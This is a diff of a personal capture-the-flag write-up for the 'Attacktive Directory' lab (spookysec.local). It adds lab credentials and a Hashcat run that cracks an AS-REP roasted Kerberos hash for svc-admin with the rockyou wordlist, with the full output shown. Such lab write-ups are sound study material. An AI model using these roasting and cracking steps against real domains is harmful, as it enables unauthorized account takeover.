@@ -7,10 +7,10 @@
 Disclaimer: This writeup is for my personal learning record only. Please kindly forgive any mistaken content. If there is any infringement, please contact me immediately and I will remove it.
 
 
-DOMAIN=spookysec.local  
-IP=10.48.128.14  
-USER=  
-PASS=  
+DOMAIN=spookysec.local 
+IP=10.48.128.14
+USER=svc-admin
+PASS=management2005
 
 ## Enumeration 
 ### Nmap
@@ -101,7 +101,70 @@ LDAP        10.48.128.14    389    ATTACKTIVEDIRECTORY [*] Windows 10 / Server 2
 LDAP        10.48.128.14    389    ATTACKTIVEDIRECTORY $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:94aebdcd6cd273eb24410102f9b3dbaa$3dff122e0df8e53665c86cbba2cf91501eed397075835746028929f02ff316258862b6c4bdd47f62f37d45f0b5526391c454196284742eb910acca5797613e6b4c4d26651b2e9fa5f78dea79788287053171ddbb14ba55017695b9c4a9a381ebc92894766e00d0f3642427a8309fc4c04debe776bcd5bf7e1466d287b483c33d973ab54f9561dd7e85d05328a36a0566c9221d1bc52a02584c838f48abcfe4d3e057f1170d59b4d6d02b8155ce7ec788c6c62a9995b661f95fa118e3a33d38338660cf14b1264579694b13a11b9179d9d97ea32e73024fb9b03428ca8f628bf193f3cd7b56cb9d992e5f4d0da3f60b3e1b61
 ```
 
+### Hashcat
+
 ```
+hashcat -m 18200 -a 0 svc-admin.asp  /usr/share/wordlists/rockyou.txt            
+hashcat (v7.1.2) starting
+
+OpenCL API (OpenCL 3.0 PoCL 7.1+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 21.1.8, SLEEF, POCL_DEBUG) - Platform #1 [The pocl project]
+============================================================================================================================================
+* Device #01: cpu--0x000, 1914/3828 MB (1914 MB allocatable), 5MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory allocated for this attack: 513 MB (2618 MB free)
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344385
+* Bytes.....: 139921507
+* Keyspace..: 14344385
+
+$krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:94aebdcd6cd273eb24410102f9b3dbaa$3dff122e0df8e53665c86cbba2cf91501eed397075835746028929f02ff316258862b6c4bdd47f62f37d45f0b5526391c454196284742eb910acca5797613e6b4c4d26651b2e9fa5f78dea79788287053171ddbb14ba55017695b9c4a9a381ebc92894766e00d0f3642427a8309fc4c04debe776bcd5bf7e1466d287b483c33d973ab54f9561dd7e85d05328a36a0566c9221d1bc52a02584c838f48abcfe4d3e057f1170d59b4d6d02b8155ce7ec788c6c62a9995b661f95fa118e3a33d38338660cf14b1264579694b13a11b9179d9d97ea32e73024fb9b03428ca8f628bf193f3cd7b56cb9d992e5f4d0da3f60b3e1b61:management2005
+                                                          
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 18200 (Kerberos 5, etype 23, AS-REP)
+Hash.Target......: $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:94aebdcd6cd...3e1b61
+Time.Started.....: Mon Dec 28 11:34:51 2026 (1 sec)
+Time.Estimated...: Mon Dec 28 11:34:52 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:  3593.9 kH/s (1.02ms) @ Accel:1024 Loops:1 Thr:1 Vec:4
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 5841920/14344385 (40.73%)
+Rejected.........: 0/5841920 (0.00%)
+Restore.Point....: 5836800/14344385 (40.69%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: manaiagal -> mamigrl1
+Hardware.Mon.#01.: Util: 81%
+
+Started: Mon Dec 28 11:34:50 2026
+Stopped: Mon Dec 28 11:34:54 2026
+
 ```
 
 ## Initial Access 
